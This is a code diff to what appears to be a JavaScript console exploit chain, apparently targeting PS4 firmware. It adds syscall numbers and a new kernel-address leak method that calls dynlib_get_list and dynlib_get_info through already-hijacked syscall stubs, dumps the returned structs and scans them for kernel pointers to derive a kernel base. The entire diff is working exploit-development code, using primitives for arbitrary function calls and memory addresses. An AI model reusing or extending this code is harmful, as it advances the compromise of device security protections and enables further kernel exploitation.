@@ -387,6 +387,16 @@ const SYS = {
   sysctl: 202,
   kill: 37,
   getppid: 39,
+  pipe2: 542,
+  kqueue: 362,
+  kevent: 363,
+  dynlib_get_list: 592,
+  dynlib_get_info: 593,
+  mprotect: 74,
+  dup: 41,
+  open: 5,
+  read: 3,
+  ioctl: 54,
 };
 const JSVALUE_UNDEFINED = new int64(0x0a, 0xfffffff7);
 const keepAlive = [];
@@ -1196,6 +1206,9 @@ let mainMf = null,
               const stubWrite = stubAddr && stubAddr.get(4);
               const stubClose = stubAddr && stubAddr.get(6);
 
+              mark("HX-LEAK", "Method C stubs: sysctl=" + !!stubSysctl +
+                   " pipe2=" + !!stubPipe2 + " getpid=" + !!stubGetpid +
+                   " write=" + !!stubWrite + " close=" + !!stubClose);
               if (stubSysctl && stubPipe2 && stubGetpid) {
                 mark("HX-LEAK", "trying kern.proc.filedesc pipe leak");
                 const pid = stubGetpid ? callAddr(stubGetpid, []).i32 : 0;
@@ -1279,6 +1292,87 @@ let mainMf = null,
               }
             } catch (leakErr) {
               mark("HX-LEAK", "filedesc failed: " + (leakErr.message || leakErr));
+            }
+          }
+
+          /* Method D: dynlib_get_info (PS4 syscall 593).
+             Returns SceKernelModuleInfo which may leak module base addresses
+             that are kernel-mapped. The struct includes mapped segments. */
+          if (!seedKbase) {
+            try {
+              const stubDynlibInfo = stubAddr.get(593);
+              const stubDynlibList = stubAddr.get(592);
+              mark("HX-LEAK", "Method D stubs: dynlib_get_info=" + !!stubDynlibInfo +
+                   " dynlib_get_list=" + !!stubDynlibList);
+              if (stubDynlibInfo) {
+                mark("HX-LEAK", "trying dynlib_get_info leak");
+                /* Get list of loaded module handles */
+                const handleBuf = new ArrayBuffer(256);
+                const handleDv = new DataView(handleBuf);
+                keepAlive.push(handleBuf, handleDv);
+                const handleAddr = bufAddr(handleBuf);
+
+                const numBuf = new ArrayBuffer(8);
+                const numDv = new DataView(numBuf);
+                keepAlive.push(numBuf, numDv);
+                const numAddr = bufAddr(numBuf);
+
+                let handles = [];
+                if (stubDynlibList) {
+                  const dlRc = callAddr(stubDynlibList, [handleAddr, 64, numAddr]);
+                  const numMods = numDv.getUint32(0, true);
+                  mark("HX-LEAK", "dynlib_get_list rc=" + dlRc.i32 + " numMods=" + numMods);
+                  for (let i = 0; i < Math.min(numMods, 64); i++) {
+                    handles.push(handleDv.getInt32(i * 4, true));
+                  }
+                } else {
+                  /* Without dynlib_get_list, try common handles 0..15 */
+                  for (let i = 0; i <= 15; i++) handles.push(i);
+                }
+
+                /* Query each module for info */
+                const infoBuf = new ArrayBuffer(0x1A8);  /* sizeof(SceKernelModuleInfo) */
+                const infoDv = new DataView(infoBuf);
+                keepAlive.push(infoBuf, infoDv);
+                const infoAddr = bufAddr(infoBuf);
+
+                for (let hi = 0; hi < handles.length && !seedKbase; hi++) {
+                  /* Zero the buffer and set size field */
+                  for (let z = 0; z < 0x1A8; z += 4) infoDv.setUint32(z, 0, true);
+                  infoDv.setUint32(0, 0x1A8, true);  /* st_size */
+
+                  const diRc = callAddr(stubDynlibInfo, [handles[hi], infoAddr]);
+                  if (diRc.i32 !== 0) continue;
+
+                  /* Dump first 128 bytes for diagnostics */
+                  var diDump = [];
+                  for (let dOff = 0; dOff < 128; dOff += 8) {
+                    const dHi = infoDv.getUint32(dOff + 4, true);
+                    const dLo = infoDv.getUint32(dOff, true);
+                    if (dHi !== 0 || dLo !== 0) {
+                      diDump.push("+" + dOff.toString(16) + "=" + dHi.toString(16) + ":" + dLo.toString(16));
+                    }
+                  }
+                  if (diDump.length > 0 && hi < 4)
+                    mark("HX-DUMP", "mod[" + handles[hi] + "]: " + diDump.slice(0, 10).join(" "));
+
+                  /* Scan entire struct for kernel pointers */
+                  for (let off = 0; off <= 0x1A0; off += 8) {
+                    const qHi = infoDv.getUint32(off + 4, true);
+                    const qLo = infoDv.getUint32(off, true);
+                    if ((qHi >>> 16) === 0xffff && (qHi & 0x8000) !== 0 &&
+                        qLo !== 0 && !(qHi === 0xffffffff && qLo < 0x1000)) {
+                      seedKbase = new int64(qLo, qHi);
+                      mark("HX-LEAK", "dynlib_get_info kptr mod=" + handles[hi] +
+                           " off=+" + off.toString(16) + "=" + qHi.toString(16) + ":" + qLo.toString(16));
+                      break;
+                    }
+                  }
+                }
+                if (!seedKbase) mark("HX-LEAK", "dynlib_get_info: no kptrs found");
+              }
+            } catch (dynErr) {
+              mark("HX-LEAK", "dynlib failed: " + (dynErr.message || dynErr));
             }
           }
 
